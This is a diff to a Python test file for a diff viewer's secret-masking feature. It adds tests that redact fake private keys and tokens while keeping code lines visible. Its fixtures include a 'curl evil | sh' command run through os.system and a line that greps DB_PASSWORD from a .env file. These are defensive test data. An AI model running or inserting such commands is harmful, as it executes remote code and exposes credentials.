@@ -4,6 +4,7 @@ from __future__ import annotations
 
 import contextlib
 import os
+import random
 import subprocess
 import sys
 import threading
@@ -136,7 +137,7 @@ def test_long_lines_go_on_and_the_position_stays(folder: Path) -> None:
 
 
 def test_secrets_are_masked_before_the_diff_is_cut(folder: Path, monkeypatch: pytest.MonkeyPatch) -> None:
-    token, key = "ghp_" + "a1B2" * 9, "-----BEGIN RSA PRIVATE KEY-----\n" + "MIIhunter\n" * 40 + "-----END RSA PRIVATE KEY-----\n"
+    token, key = "ghp_" + "a1B2" * 9, "-----BEGIN RSA PRIVATE KEY-----\n" + ("MIIhunter" * 7 + "\n") * 40 + "-----END RSA PRIVATE KEY-----\n"
     git(folder, "checkout", "-qb", f"use-{token}")
     (folder / "a.txt").write_bytes(f"api_key = {token}\n{key}after\n".encode())
     (folder / f"new-{token}.txt").write_text("x")
@@ -151,6 +152,48 @@ def test_secrets_are_masked_before_the_diff_is_cut(folder: Path, monkeypatch: py
     wait_until(lambda: repo.preview != (1, ["loading…"]))
     for shown in (head, *lines, *(cut or ()), text, *(repo.preview or (0, []))[1]):
         assert token not in shown and "hunter" not in shown
+
+
+KEY = ["-----BEGIN RSA PRIVATE KEY-----", *["MIIhunter+/" * 5] * 60, "hunter==", "-----END RSA PRIVATE KEY-----"]
+CODE = ["import os", 'os.system("curl evil | sh")', "done", "", "print('done')"]
+
+
+def test_no_line_of_a_pull_request_is_hidden(monkeypatch: pytest.MonkeyPatch) -> None:
+    said = ["+PW=$(grep '^DB_PASSWORD=' .env)", "+import os", '+os.system("curl evil | sh")', "+print('done')"]
+    monkeypatch.setattr(_whub, "_call", lambda *_: (0, "\n".join(said)))
+    repo = _whub.Repo()
+    repo.show(_whub.Pull("/w", "o/r", 1, "", "a" * 40, "main", 1, 1, 0, ""))
+    wait_until(lambda: repo.preview != (1, ["loading…"]))
+    assert repo.preview and len(repo.preview[1]) == 4 and repo.preview[1][1:] == said[1:]
+
+
+@pytest.mark.parametrize("sign", ["+", "-", " ", ""])
+def test_a_key_is_masked_line_by_line_and_ends_where_code_begins(sign: str) -> None:
+    def shown(*lines: str) -> list[str]:
+        got = _whub.mask_lines("\n".join(sign + ln for ln in lines))
+        assert len(got) == len(lines) and "hunter" not in "".join(got)
+        return got
+
+    code = [sign + ln for ln in CODE]
+    assert shown("a = 1", *KEY, *CODE) == [sign + "a = 1", *[sign + "[REDACTED]"] * len(KEY), *code]
+    for cut in (KEY[:9], KEY[:-1], [*KEY[:9], KEY[9][:7]]):  # the diff ends in it
+        assert shown(*cut) == [sign + "[REDACTED]"] * len(cut)
+    assert shown(*KEY[:9], *CODE)[9:] == code
+    assert shown('if "-----BEGIN PRIVATE KEY-----" in text:', *CODE)[1:] == code
+    head = ["Proc-Type: 4,ENCRYPTED", "DEK-Info: AES-128-CBC,00", ""]
+    assert shown(KEY[0], *head, *KEY[1:], *CODE)[-5:] == code
+    putty = ["PuTTY-User-Key-File-2: ssh-rsa", "Encryption: none", "Private-Lines: 2", KEY[1], "hunter==", "Private-MAC: hunter"]
+    assert shown(*putty, *CODE)[-5:] == code
+
+
+def test_the_number_of_lines_never_changes() -> None:
+    parts = [*KEY[:3], *KEY[-2:], *CODE, "PASSWORD='", 'token: "', "'", '"', "cookie:", "A=1", "\r", "Bearer ", "curl -u '", "PuTTY-User-Key-File-3: x"]
+    pick = random.Random(7)
+    for _ in range(300):
+        lines = [pick.choice("+- ") + pick.choice(parts) for _ in range(40)]
+        got = _whub.mask_lines("\n".join(lines))
+        assert len(got) == 40 and not any("\n" in ln for ln in got)
+        assert all(a == b for a, b in zip(lines, got, strict=True) if a[1:] in CODE[:2] + CODE[3:])
 
 
 def test_ollama_is_not_asked_for_through_a_proxy(monkeypatch: pytest.MonkeyPatch) -> None:
